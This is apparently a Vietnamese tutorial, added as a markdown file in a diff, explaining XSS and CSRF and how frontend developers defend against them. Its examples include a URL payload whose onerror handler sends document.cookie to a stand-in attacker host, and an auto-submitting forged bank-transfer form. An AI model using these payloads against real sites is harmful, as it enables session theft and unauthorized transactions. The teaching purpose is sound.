@@ -1,0 +1,175 @@
+Hai lỗi này nhắm vào **trình duyệt của người dùng** chứ không phải máy chủ, và là mối quan tâm hàng đầu của lập trình viên frontend. **XSS** làm trình duyệt chạy mã của kẻ tấn công **trong trang của bạn**. **CSRF** lừa trình duyệt gửi yêu cầu **mà người dùng không định gửi**. Hiểu cơ chế giúp bạn thấy vì sao các quy tắc (escape, `HttpOnly`, `SameSite`, CSP) không phải thủ tục vô nghĩa.
+
+## XSS: Cross-Site Scripting
+
+XSS xảy ra khi ứng dụng đưa **dữ liệu không đáng tin** (nội dung người dùng nhập, tham số URL) vào trang HTML mà **không xử lý**, nên trình duyệt hiểu nó là mã.
+
+### Ví dụ lỗi
+
+Một trang tìm kiếm hiện lại từ khoá:
+
+```js
+// NGUY HIỂM
+const tuKhoa = new URLSearchParams(location.search).get("q");
+document.getElementById("ketqua").innerHTML = "Kết quả cho: " + tuKhoa;
+```
+
+Kẻ tấn công gửi nạn nhân liên kết:
+
+```text
+https://example.com/tim?q=<img src=x onerror="fetch('https://ke-xau.example/?c='+document.cookie)">
+```
+
+Khi nạn nhân mở, ảnh lỗi và `onerror` chạy mã của kẻ tấn công **với đầy đủ quyền của trang** `example.com`: đọc cookie, đọc `localStorage`, gửi yêu cầu thay người dùng, sửa giao diện để đánh cắp mật khẩu. Đây là sự chiếm quyền kiểm soát phiên làm việc.
+
+### Ba loại XSS
+
+| Loại | Dữ liệu đến từ đâu | Ví dụ |
+| --- | --- | --- |
+| **Reflected** (phản xạ) | Tham số URL trả lại trong phản hồi | Liên kết tìm kiếm độc hại |
+| **Stored** (lưu trữ) | Lưu trong cơ sở dữ liệu, hiện cho mọi người xem | Bình luận chứa mã, nguy hiểm nhất |
+| **DOM-based** | Mã JavaScript phía client đưa dữ liệu vào DOM | `innerHTML`, `document.write` với `location.hash` |
+
+### Cách phòng thủ
+
+**1. Mã hoá đầu ra theo ngữ cảnh** (output encoding). Biến ký tự đặc biệt thành thực thể để nó hiển thị như chữ chứ không được hiểu là thẻ:
+
+```js
+function escapeHtml(s) {
+  return String(s)
+    .replaceAll("&", "&amp;")
+    .replaceAll("<", "&lt;")
+    .replaceAll(">", "&gt;")
+    .replaceAll('"', "&quot;")
+    .replaceAll("'", "&#39;");
+}
+
+escapeHtml('<img src=x onerror="alert(1)">');
+// "&lt;img src=x onerror=&quot;alert(1)&quot;&gt;"
+```
+
+**2. Dùng API an toàn của DOM.** Đưa **văn bản** chứ không phải HTML:
+
+```js
+el.textContent = tuKhoa;            // an toàn: luôn là chữ
+el.setAttribute("title", tuKhoa);   // an toàn với thuộc tính thường
+// el.innerHTML = tuKhoa;           // nguy hiểm
+```
+
+**3. Framework hiện đại tự escape.** React, Vue, Angular mặc định mã hoá mọi giá trị chèn vào:
+
+```jsx
+function KetQua({ tuKhoa }) {
+  return <p>Kết quả cho: {tuKhoa}</p>;      // an toàn: {tuKhoa} là chữ
+}
+```
+
+Nơi bạn **tự tắt** sự bảo vệ ấy là chỗ nguy hiểm: `dangerouslySetInnerHTML` (React), `v-html` (Vue), `[innerHTML]` (Angular), và `href` hay `src` nhận URL từ người dùng (`javascript:alert(1)`):
+
+```jsx
+// NGUY HIỂM
+<div dangerouslySetInnerHTML={{ __html: binhLuan }} />
+<a href={duongDanNguoiDung}>Xem</a>        // có thể là "javascript:..."
+```
+
+Khi buộc phải cho hiển thị HTML của người dùng (trình soạn thảo văn bản giàu định dạng), **làm sạch bằng thư viện** như DOMPurify, không tự viết bộ lọc:
+
+```js
+import DOMPurify from "dompurify";
+el.innerHTML = DOMPurify.sanitize(htmlNguoiDung);
+```
+
+Kiểm tra URL bằng danh sách giao thức cho phép:
+
+```js
+function urlAnToan(chuoi) {
+  try {
+    const u = new URL(chuoi, location.origin);
+    return ["http:", "https:", "mailto:"].includes(u.protocol) ? u.href : "#";
+  } catch {
+    return "#";
+  }
+}
+```
+
+**4. Content Security Policy (CSP).** Header HTTP bảo trình duyệt **chỉ chạy mã từ nguồn cho phép**, làm XSS khó khai thác ngay cả khi lọt:
+
+```http
+Content-Security-Policy: default-src 'self'; script-src 'self' 'nonce-r4nd0m'; object-src 'none'; base-uri 'none'
+```
+
+Tránh `'unsafe-inline'` và `'unsafe-eval'` cho script. Dùng chế độ `Content-Security-Policy-Report-Only` để thử trước khi bắt buộc.
+
+**5. Giảm thiệt hại.** Cookie phiên `HttpOnly` để XSS không đọc được; đừng để token dài hạn trong `localStorage`; chặn tải trang vào khung (`frame-ancestors`).
+
+## CSRF: Cross-Site Request Forgery
+
+Trình duyệt **tự động gửi cookie** kèm mọi yêu cầu tới một tên miền, kể cả khi yêu cầu được kích hoạt từ trang **khác**. CSRF lợi dụng điều này.
+
+### Ví dụ
+
+Bạn đã đăng nhập `ngan-hang.example`. Bạn mở một trang độc hại có chứa:
+
+```html
+<form action="https://ngan-hang.example/chuyen-tien" method="POST" id="f">
+  <input type="hidden" name="den" value="tai-khoan-ke-xau">
+  <input type="hidden" name="so-tien" value="10000000">
+</form>
+<script>document.getElementById("f").submit();</script>
+```
+
+Trình duyệt gửi yêu cầu POST tới ngân hàng **kèm cookie phiên của bạn**, và ngân hàng thấy một yêu cầu "hợp lệ từ người dùng đã đăng nhập". Kẻ tấn công không đọc được phản hồi, nhưng không cần: hành động đã xảy ra.
+
+### Cách phòng thủ
+
+**1. Cookie `SameSite`.** `SameSite=Lax` (mặc định ở trình duyệt hiện đại) và `Strict` yêu cầu trình duyệt **không gửi cookie** trong các yêu cầu chéo trang (trừ điều hướng GET an toàn với Lax). Đây là hàng rào đầu tiên và hiệu quả nhất.
+
+**2. Token CSRF.** Server sinh một giá trị ngẫu nhiên gắn với phiên, nhúng vào form hoặc header tuỳ chỉnh, và kiểm tra khi nhận yêu cầu thay đổi dữ liệu. Kẻ tấn công không biết token nên không giả mạo được:
+
+```jsx
+<form method="POST" action="/chuyen-tien">
+  <input type="hidden" name="csrf" value={tokenCsrf} />
+  {/* ... */}
+</form>
+```
+
+**3. Kiểm tra `Origin` hoặc `Referer`** của yêu cầu có khớp tên miền mình không.
+
+**4. Yêu cầu header tuỳ chỉnh** (như `Content-Type: application/json` hoặc `Authorization`) cho API: form HTML chéo trang không đặt được các header này, và đặt bằng JavaScript thì bị CORS chặn.
+
+**5. Dùng đúng phương thức**: thao tác thay đổi dữ liệu **không bao giờ** là GET, vì GET có thể bị kích hoạt dễ dàng qua `<img src>` hay liên kết.
+
+Khi dùng token trong header `Authorization` (không phải cookie), API không bị CSRF vì trình duyệt không tự gửi header đó; nhưng token đó trong `localStorage` lại dễ bị XSS đọc. Mỗi lựa chọn có đánh đổi riêng, nên mới có khuyến nghị cookie `HttpOnly` cộng `SameSite` cộng token CSRF.
+
+## Phân biệt XSS và CSRF
+
+| | XSS | CSRF |
+| --- | --- | --- |
+| Kẻ tấn công làm gì | Chạy **mã của hắn** trong trang của bạn | Khiến trình duyệt **gửi yêu cầu** như người dùng |
+| Cần lỗ hổng trong trang bạn | Có (không escape dữ liệu) | Không cần mã độc trong trang; cần thiếu bảo vệ |
+| Đọc được dữ liệu | Có | Không (chỉ thực hiện hành động) |
+| Khắc phục chính | Escape đầu ra, CSP, thư viện làm sạch | `SameSite`, token CSRF |
+
+XSS **mạnh hơn** CSRF: có XSS thì kẻ tấn công vượt được cả bảo vệ CSRF vì hắn chạy trong chính trang của bạn.
+
+## Các lỗi liên quan phía trình duyệt
+
+- **Clickjacking**: trang độc hại nhúng trang của bạn trong khung trong suốt để lừa bấm. Chống bằng `X-Frame-Options: DENY` hoặc CSP `frame-ancestors 'none'`.
+- **Mở chuyển hướng** (open redirect): `?tiep=https://ke-xau` được chuyển thẳng; kiểm tra địa chỉ đích thuộc danh sách cho phép.
+- **Liên kết `target="_blank"`** từng cho trang đích truy cập `window.opener`; trình duyệt hiện đại tự thêm `noopener`, nhưng vẫn nên ghi rõ.
+
+## Lỗi thường gặp
+
+- **Dùng `innerHTML` hoặc `dangerouslySetInnerHTML`** với dữ liệu người dùng mà không làm sạch.
+- **Tự viết bộ lọc HTML** thay vì thư viện đã kiểm chứng.
+- **Đặt `href` hoặc `src` từ dữ liệu người dùng** mà không kiểm tra giao thức.
+- **Thiếu CSP** hoặc đặt `unsafe-inline`.
+- **Cookie phiên không có `HttpOnly`, `Secure`, `SameSite`**.
+- **Thao tác thay đổi dữ liệu bằng GET**.
+
+## Tóm tắt
+
+- XSS: mã của kẻ tấn công chạy trong trang bạn; phòng bằng escape đầu ra, `textContent`, framework tự escape, làm sạch HTML bằng thư viện, CSP, cookie `HttpOnly`.
+- Cẩn thận nhất ở `dangerouslySetInnerHTML`, `innerHTML` và URL từ người dùng.
+- CSRF: trình duyệt tự gửi cookie khiến yêu cầu giả mạo thành công; phòng bằng `SameSite`, token CSRF, kiểm tra `Origin`, không đổi dữ liệu bằng GET.
+- XSS mạnh hơn CSRF và có thể vượt qua bảo vệ CSRF.
